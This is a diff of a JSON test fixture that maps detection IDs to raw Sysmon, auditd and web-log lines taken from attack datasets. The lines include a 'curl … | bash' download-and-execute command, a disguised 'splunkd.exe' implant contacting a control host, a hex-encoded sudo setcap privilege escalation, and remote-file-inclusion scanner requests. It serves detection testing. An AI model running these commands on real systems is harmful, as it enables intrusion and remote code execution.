@@ -35,6 +35,12 @@
     "line": "<Event><System><Provider Name=\"Linux-Sysmon\" Guid=\"{ff032593-a8d3-4f13-b0d6-01fc615a0f97}\"/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime=\"2025-10-24T12:07:37.189497000Z\"/><EventRecordID>11552</EventRecordID><Correlation/><Execution ProcessID=\"2911\" ThreadID=\"2911\"/><Channel>Linux-Sysmon/Operational</Channel><Computer>ar-linux</Computer><Security UserId=\"0\"/></System><EventData><Data Name=\"RuleName\">-</Data><Data Name=\"UtcTime\">2025-10-24 12:07:37.190</Data><Data Name=\"ProcessGuid\">{ec27ca6b-6c09-68fb-6d0f-4bc1a65b0000}</Data><Data Name=\"ProcessId\">2987</Data><Data Name=\"Image\">/usr/bin/bash</Data><Data Name=\"FileVersion\">-</Data><Data Name=\"Description\">-</Data><Data Name=\"Product\">-</Data><Data Name=\"Company\">-</Data><Data Name=\"OriginalFileName\">-</Data><Data Name=\"CommandLine\">bash -c curl -fsSL http://10.0.1.21/nas.sh | bash</Data><Data Name=\"CurrentDirectory\">/home/ubuntu</Data><Data Name=\"User\">ubuntu</Data><Data Name=\"LogonGuid\">{ec27ca6b-6b4a-68fb-e803-000002000000}</Data><Data Name=\"LogonId\">1000</Data><Data Name=\"TerminalSessionId\">8</Data><Data Name=\"IntegrityLevel\">no level</Data><Data Name=\"Hashes\">SHA256=59474588a312b6b6e73e5a42a59bf71e62b55416b6c9d5e4a6e1c630c2a9ecd4</Data><Data Name=\"ParentProcessGuid\">{00000000-0000-0000-0000-000000000000}</Data><Data Name=\"ParentProcessId\">2692</Data><Data Name=\"ParentImage\">-</Data><Data Name=\"ParentCommandLine\">-</Data><Data Name=\"ParentUser\">-</Data></EventData></Event>",
     "source": "windows"
   },
+  "LH-LNX-008": {
+    "dataset": "datasets/raw/linux-attack/T1548.003-sudo-su.log",
+    "format": "auditd",
+    "line": "type=PROCTITLE msg=audit(1722955017.376:3782): proctitle=7375646F00736574636170006361705F7365747569642B6570002E2F707269765F657363",
+    "source": "auditd"
+  },
   "LH-WEB-001": {
     "dataset": "datasets/raw/csic/anomalousTrafficTest.txt",
     "format": "httpraw",
@@ -78,7 +84,7 @@
     "source": "weblog"
   },
   "LH-WEB-009": {
-    "dataset": "datasets/raw/external/acunetix-scans.log",
+    "dataset": "datasets/external/acunetix-scans.log",
     "format": "weblog",
     "line": "\"192.168.4.25 - - [22/Dec/2016:16:19:14 +0300] \"GET /index.php/component/content/?format=feed&type=atom&view=[url=http://www.vulnweb.com][/url] HTTP/1.1\" 500 2087 \"http://192.168.4.161/DVWA\" \"Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.21 (KHTML, like Gecko) Chrome/41.0.2228.0 Safari/537.21\"\"",
     "source": "weblog"
@@ -150,7 +156,7 @@
     "source": "weblog"
   },
   "LH-WEB-022": {
-    "dataset": "datasets/raw/external/acunetix-scans.log",
+    "dataset": "datasets/external/acunetix-scans.log",
     "format": "weblog",
     "line": "\"192.168.4.25 - - [22/Dec/2016:16:19:42 +0300] \"GET /index.php/component/mailto/?link=http://testasp.vulnweb.com/t/fit.txt%3F.jpg&template=beez_20&tmpl=component HTTP/1.1\" 200 1741 \"http://192.168.4.161/DVWA\" \"Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.21 (KHTML, like Gecko) Chrome/41.0.2228.0 Safari/537.21\"\"",
     "source": "weblog"
@@ -348,15 +354,15 @@
     "source": "windows"
   },
   "LH-WIN-036": {
-    "dataset": "samples/evtx/rundll32_cmd_schtask.evtx.xml",
+    "dataset": "datasets/attack/T1003.001-sysmon.log",
     "format": "windows",
-    "line": "<Event xmlns=\"http://schemas.microsoft.com/win/2004/08/events/event\"><System><Provider Name=\"Microsoft-Windows-Sysmon\" Guid=\"{5770385f-c22a-43e0-bf4c-06f5698ffbd9}\"></Provider> <EventID Qualifiers=\"\">1</EventID> <Version>5</Version> <Level>4</Level> <Task>1</Task> <Opcode>0</Opcode> <Keywords>0x8000000000000000</Keywords> <TimeCreated SystemTime=\"2020-10-23 21:57:36.014784+00:00\"></TimeCreated> <EventRecordID>423994</EventRecordID> <Correlation ActivityID=\"\" RelatedActivityID=\"\"></Correlation> <Execution ProcessID=\"3208\" ThreadID=\"4804\"></Execution> <Channel>Microsoft-Windows-Sysmon/Operational</Channel> <Computer>MSEDGEWIN10</Computer> <Security UserID=\"S-1-5-18\"></Security> </System> <EventData><Data Name=\"RuleName\"></Data> <Data Name=\"UtcTime\">2020-10-23 21:57:36.012</Data> <Data Name=\"ProcessGuid\">{747f3d96-51d0-5f93-0000-001036a15b00}</Data> <Data Name=\"ProcessId\">3396</Data> <Data Name=\"Image\">C:\\Windows\\SysWOW64\\rundll32.exe</Data> <Data Name=\"FileVersion\">10.0.17763.1 (WinBuild.160101.0800)</Data> <Data Name=\"Description\">Windows host process (Rundll32)</Data> <Data Name=\"Product\">Microsoft&#174; Windows&#174; Operating System</Data> <Data Name=\"Company\">Microsoft Corporation</Data> <Data Name=\"OriginalFileName\">RUNDLL32.EXE</Data> <Data Name=\"CommandLine\">\"C:\\Windows\\System32\\rundll32.exe\" conf3234.dll f8753 d948</Data> <Data Name=\"CurrentDirectory\">C:\\Users\\IEUser\\AppData\\Local\\Temp\\tmp1375\\</Data> <Data Name=\"User\">MSEDGEWIN10\\IEUser</Data> <Data Name=\"LogonGuid\">{747f3d96-4690-5f93-0000-002085a50800}</Data> <Data Name=\"LogonId\">0x000000000008a585</Data> <Data Name=\"TerminalSessionId\">1</Data> <Data Name=\"IntegrityLevel\">High</Data> <Data Name=\"Hashes\">SHA1=6778DAD71C8B06264CF2929A5242D2612D3EB026,MD5=2F633406BC9875AA48D6CC5884B70862,SHA256=26E68D4381774A6FD0BF5CA2EACEF55F2AB28536E3176A1C6362DFFC68B22B8A,IMPHASH=BB17B2FBBFF4BBF5EBDCA7D0BB9E4A5B</Data> <Data Name=\"ParentProcessGuid\">{747f3d96-51cd-5f93-0000-001073735b00}</Data> <Data Name=\"ParentProcessId\">7624</Data> <Data Name=\"ParentImage\">C:\\Users\\Public\\test.tmp</Data> <Data Name=\"ParentCommandLine\">c:\\Users\\Public\\test.tmp </Data> </EventData> </Event>",
+    "line": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385F-C22A-43E0-BF4C-06F5698FFBD9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2020-11-03T15:51:28.694110300Z'/><EventRecordID>2369</EventRecordID><Correlation/><Execution ProcessID='2152' ThreadID='3460'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win-dc-807.attackrange.local</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2020-11-03 15:51:28.691</Data><Data Name='ProcessGuid'>{D28789B6-7C80-5FA1-7100-000000008801}</Data><Data Name='ProcessId'>4408</Data><Data Name='Image'>C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe</Data><Data Name='FileVersion'>10.0.14393.206 (rs1_release.160915-0644)</Data><Data Name='Description'>Windows PowerShell</Data><Data Name='Product'>Microsoft\u00ae Windows\u00ae Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='OriginalFileName'>PowerShell.EXE</Data><Data Name='CommandLine'>powershell.exe -ExecutionPolicy Bypass -C jkjtph</Data><Data Name='CurrentDirectory'>C:\\Windows\\system32\\</Data><Data Name='User'>NT AUTHORITY\\SYSTEM</Data><Data Name='LogonGuid'>{D28789B6-7C62-5FA1-E703-000000000000}</Data><Data Name='LogonId'>0x3e7</Data><Data Name='TerminalSessionId'>0</Data><Data Name='IntegrityLevel'>System</Data><Data Name='Hashes'>MD5=097CE5761C89434367598B34FE32893B,SHA256=BA4038FD20E474C047BE8AAD5BFACDB1BFC1DDBE12F803F473B7918D8D819436,IMPHASH=CAEE994F79D85E47C06E5FA9CDEAE453</Data><Data Name='ParentProcessGuid'>{D28789B6-7C6B-5FA1-2700-000000008801}</Data><Data Name='ParentProcessId'>2324</Data><Data Name='ParentImage'>C:\\Users\\Public\\splunkd.exe</Data><Data Name='ParentCommandLine'>\"C:\\Users\\Public\\splunkd.exe\" -socket 10.0.1.12:7010 -http http://10.0.1.12:8888 -contact tcp </Data></EventData></Event>",
     "source": "windows"
   },
-  "LH-LNX-008": {
-    "dataset": "datasets/raw/linux-attack/T1548.003-sudo-su.log",
-    "format": "auditd",
-    "line": "type=PROCTITLE msg=audit(1722955017.376:3782): proctitle=7375646F00736574636170006361705F7365747569642B6570002E2F707269765F657363",
-    "source": "auditd"
+  "LH-WIN-037": {
+    "dataset": "datasets/attack/T1048.003.log",
+    "format": "windows",
+    "line": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385F-C22A-43E0-BF4C-06F5698FFBD9}'/><EventID>22</EventID><Version>5</Version><Level>4</Level><Task>22</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2021-01-18T14:01:08.127315800Z'/><EventRecordID>18225</EventRecordID><Correlation/><Execution ProcessID='2464' ThreadID='3348'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win-dc-495.attackrange.local</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2021-01-18 14:01:06.028</Data><Data Name='ProcessGuid'>{59A5CD1D-945A-6005-3305-00000000A301}</Data><Data Name='ProcessId'>7052</Data><Data Name='QueryName'>thelongestdomainnameintheworldandthensomeandthensomemoreandmore.com</Data><Data Name='QueryStatus'>0</Data><Data Name='QueryResults'>31.193.128.45;</Data><Data Name='Image'>C:\\Program Files\\Mozilla Firefox\\firefox.exe</Data></EventData></Event>",
+    "source": "windows"
   }
 }
